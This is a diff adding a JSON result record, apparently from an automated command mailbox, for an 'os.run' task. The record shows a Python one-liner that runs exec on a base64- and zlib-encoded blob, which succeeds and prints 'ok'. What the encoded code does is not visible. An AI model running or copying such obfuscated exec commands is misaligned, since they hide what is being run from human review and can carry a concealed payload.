@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-v7-small-001",
+  "replyTo": "task-20261202-v7-small-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T15:15:49.491471+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp1T01rhDAQvfsrvI1CEq37BYKn3go9tbdlKVlNbKom6UyUXUr/e+OWsqfO4Q3vzXswz0zeYUhpPnt0rSJijhLfwGNdPBk7E39WnZGFRGUlNz3v+gunq235cuBR6xSKyW8hcSQmOUQvUnYPv0jbnd2lWA40yXEEpi6GwpsbmlecVZ5oh2lIjU2PpdixvShZVYk922wi20U41Uka5/6dwNlmR9B68qoHBvy6whJBITpcCREwCpiFPBIDzMelUU6K6tX3cAvoiNTKUTVVWdb8Jn7+3rfA9L8Niq/wLT58DyfWvqv2r4dHY0MGboD8BwK2acw=')).decode())\nok\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-184549.log",
+    "duration_ms": 3043,
+    "success": true
+  }
+}
